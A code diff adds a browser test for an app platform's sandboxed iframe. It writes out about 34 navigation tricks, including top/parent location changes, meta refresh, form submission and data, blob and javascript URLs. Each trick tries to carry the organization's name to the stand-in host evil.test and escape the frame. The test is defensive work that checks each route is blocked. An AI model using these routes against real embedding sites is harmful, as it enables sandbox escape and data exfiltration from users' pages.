@@ -1,7 +1,7 @@
 import assert from "node:assert/strict";
 import { readFile } from "node:fs/promises";
 import test from "node:test";
-import { chromium, type Browser, type Page } from "playwright-core";
+import { chromium, type Browser, type Frame, type Page } from "playwright-core";
 import { buildApp } from "../app-studio/bundle.js";
 import { contentOrigin, frameDocument } from "../app-studio/kit.js";
 
@@ -207,6 +207,114 @@ for (const source of ["inline", "host"] as const) test(`a custom app runs in a f
   assert.equal(await frame.locator("#icon").evaluate((node) => getComputedStyle(node, "::before").content.codePointAt(1)), 0xf005);
   assert.equal(await frame.locator("#icon").evaluate(() => document.fonts.check('900 16px "Font Awesome 6 Free"', "")), true);
   await page.close();
+});
+
+// Leaving by navigating. A frame may always try to load another address into itself, and nothing in its own document
+// can forbid that, so this is its own test: each way is tried in a fresh frame (one that worked would replace the
+// app, and one that is refused leaves an error page where the app was), after a real click, carrying the
+// organization's name in the address. "Outside" here is anywhere at all: another site, the content host, and
+// FirstMate's own site, which the frame has no business loading either.
+const ESCAPE_ROUTES = ["location_href", "location_assign", "location_replace", "location_object", "location_search", "location_reload", "location_own_site", "location_content_host",
+  "link_click", "link_parent", "link_top", "link_blank", "link_download", "link_base", "meta_refresh", "open_self", "open_parent", "open_top", "form_get",
+  "history_push", "history_back", "navigation_api", "parent_location", "parent_replace", "top_location", "top_replace", "top_frames",
+  "data_document", "blob_document", "javascript_document", "child_frame", "child_frame_address", "child_navigates_app", "object_embed"] as const;
+const ESCAPE = (route: string) => `import { fm, ui } from "firstmate";
+const ROUTE = ${JSON.stringify(route)};
+export default function start({ root }) {
+  const org = encodeURIComponent(fm.context.organization.name);
+  const target = "http://evil.test/collect?route=" + ROUTE + "&org=" + org;
+  const leave = 'location.replace("' + target + '")';
+  const link = (href, name, extra) => { const node = document.createElement("a"); node.href = href; if (name) node.target = name; Object.assign(node, extra || {}); node.textContent = "out"; document.body.append(node); node.click(); };
+  const child = (code) => { const node = document.createElement("iframe"); node.srcdoc = "<script>" + code + "</scr" + "ipt>"; document.body.append(node); };
+  const quiet = (run) => { try { run(); } catch (_) {} };
+  const routes = {
+    location_href: () => { location.href = target; },
+    location_assign: () => location.assign(target),
+    location_replace: () => location.replace(target),
+    location_object: () => { window.location = target; },
+    location_search: () => { location.search = "?org=" + org; },
+    location_reload: () => location.reload(),
+    location_own_site: () => { location.href = "/secret?org=" + org; },
+    location_content_host: () => { location.href = "http://content.test/frame/v1/shell.html?org=" + org; },
+    link_click: () => link(target),
+    link_parent: () => link(target, "_parent"),
+    link_top: () => link(target, "_top"),
+    link_blank: () => link(target, "_blank"),
+    link_download: () => link(target, "", { download: "notes.txt" }),
+    link_base: () => { const base = document.createElement("base"); base.href = "http://evil.test/"; document.head.append(base); link("collect?route=" + ROUTE + "&org=" + org); },
+    meta_refresh: () => { const meta = document.createElement("meta"); meta.httpEquiv = "refresh"; meta.content = "0;url=" + target; document.head.append(meta); },
+    open_self: () => window.open(target, "_self"),
+    open_parent: () => window.open(target, "_parent"),
+    open_top: () => window.open(target, "_top"),
+    form_get: () => { const form = document.createElement("form"); form.action = "http://evil.test/collect"; form.method = "get"; const field = document.createElement("input"); field.name = "org"; field.value = org; form.append(field); document.body.append(form); form.submit(); },
+    history_push: () => { quiet(() => history.pushState(null, "", target)); quiet(() => history.replaceState(null, "", target)); location.reload(); },
+    history_back: () => { quiet(() => history.back()); quiet(() => history.go(-1)); quiet(() => navigation.back()); quiet(() => navigation.traverseTo(navigation.entries()[0].key)); },
+    navigation_api: () => { navigation.navigate(target); },
+    parent_location: () => { window.parent.location.href = target; },
+    parent_replace: () => window.parent.location.replace(target),
+    top_location: () => { window.top.location.href = target; },
+    top_replace: () => window.top.location.replace(target),
+    top_frames: () => { for (let index = 0; index < 4; index += 1) { quiet(() => { window.top.frames[index].location.href = target; }); quiet(() => { window.parent.frames[index].location.href = target; }); } },
+    data_document: () => { location.href = "data:text/html," + encodeURIComponent("<script>" + leave + "</scr" + "ipt>"); },
+    blob_document: () => { location.href = URL.createObjectURL(new Blob(["<script>" + leave + "</scr" + "ipt>"], { type: "text/html" })); },
+    javascript_document: () => { location.href = "javascript:'<script>" + leave.replace(/"/g, "\\\\x22") + "</scr" + "ipt>'"; },
+    child_frame: () => child(leave),
+    child_frame_address: () => { const node = document.createElement("iframe"); node.src = target; document.body.append(node); setTimeout(() => quiet(() => { node.contentWindow.location.href = target; }), 100); },
+    child_navigates_app: () => child("parent.location.replace('" + target + "'); top.location.replace('" + target + "'); parent.parent.location.replace('" + target + "')"),
+    object_embed: () => { const object = document.createElement("object"); object.data = target; const embed = document.createElement("embed"); embed.src = target; document.body.append(object, embed); }
+  };
+  const go = ui.button({ label: "Go", onClick: () => { routes[ROUTE](); } });
+  go.id = "go";
+  root.append(ui.el("p", { id: "ready", text: "ready " + fm.context.organization.name }), go);
+}
+`;
+/** The frame an app's own document is in (the one holding `selector`), wherever in the page's frames that is. */
+async function appFrame(page: Page, selector: string, timeout = 20000): Promise<Frame> {
+  for (const until = Date.now() + timeout; Date.now() < until; await page.waitForTimeout(50)) {
+    for (const frame of page.frames()) if (frame !== page.mainFrame() && await frame.locator(selector).count().catch(() => 0)) return frame;
+  }
+  throw new Error(`No frame shows ${selector}.`);
+}
+for (const source of ["inline", "host"] as const) test(`an app cannot leave its frame by navigating it, or anything else, to another address (${source === "host" ? "document from the content host" : "document from the page"})`, async () => {
+  const failures: string[] = [], after: Record<string, string> = {};
+  const attempt = async (route: string) => {
+    const manifest = JSON.stringify({ manifest: 1, kit: "1", surfaces: { portal_tab: { entry: "src/main.js" } } });
+    const { page, seen } = await open(browser, { "app.json": manifest, "src/main.js": ESCAPE(route) }, source === "host" ? { frameOrigin: CONTENT, content: "shell" } : {});
+    const fail = (message: string) => failures.push(`${route}: ${message}`);
+    try {
+      const frame = await appFrame(page, "#go");
+      // The page has somewhere to go back to, and a mark that a reload of it would lose.
+      await page.evaluate(`history.pushState(null, "", "#apps"); window.stillHere = "yes";`);
+      await frame.locator("#go").click({ timeout: 5000 }).catch(() => undefined);
+      await page.waitForTimeout(900);
+      if (seen.outside.length) fail(`a request left for ${seen.outside.join(", ")}`);
+      const content = seen.content.join(", ");
+      if (content !== (source === "host" ? "/frame/v1/shell.html" : "")) fail(`the content host was asked for ${content || "nothing"}`);
+      if (page.url() !== "http://host.test/#apps" || await page.evaluate("window.stillHere").catch(() => "") !== "yes") fail(`the page around the app went to ${page.url()}`);
+      if (page.context().pages().length !== 1) fail("a window was opened");
+      // What is in the app's place now: the app, or nothing of anyone else's. The frame the page made is still its own.
+      const outer = page.locator(`iframe[data-fm-app="${APP}"]`);
+      if (await outer.count() !== 1 || await outer.getAttribute("sandbox") !== "allow-scripts" || await outer.getAttribute(source === "host" ? "src" : "srcdoc") === null) fail("the page's frame was replaced");
+      const shown: string[] = [];
+      for (const inner of page.frames()) {
+        if (inner === page.mainFrame()) continue;
+        const address = inner.url();
+        if (/^https?:/i.test(address) && address !== `${CONTENT}/frame/v1/shell.html`) fail(`a frame shows ${address}`);
+        const words = String(await inner.evaluate("document.body ? document.body.innerText : ''").catch(() => ""));
+        if (/reached|secret|404 Not Found/.test(words)) fail(`a frame shows an outside document: ${words.slice(0, 80)}`);
+        shown.push(words.includes("ready Acme Roofing") ? "the app" : address.startsWith("chrome-error:") ? "the browser's blocked page" : words.trim() ? `"${words.trim().slice(0, 60)}"` : "");
+      }
+      after[route] = shown.filter(Boolean).join(" + ") || "nothing";
+    } catch (error) {
+      fail(String((error as Error)?.message || error).split("\n")[0]!);
+    } finally {
+      await page.close();
+    }
+  };
+  // A few at a time: each is its own page and its own build.
+  for (let index = 0; index < ESCAPE_ROUTES.length; index += 6) await Promise.all(ESCAPE_ROUTES.slice(index, index + 6).map(attempt));
+  console.log(`after each attempt (${source}): ${JSON.stringify(after)}`);
+  assert.deepEqual(failures, [], "no way of navigating gets a request out, moves the page, or puts another document in the app's place");
 });
 
 test("the frame falls back to the page's own copy when the content host is off, unreachable, wrong or the page is offline", async () => {
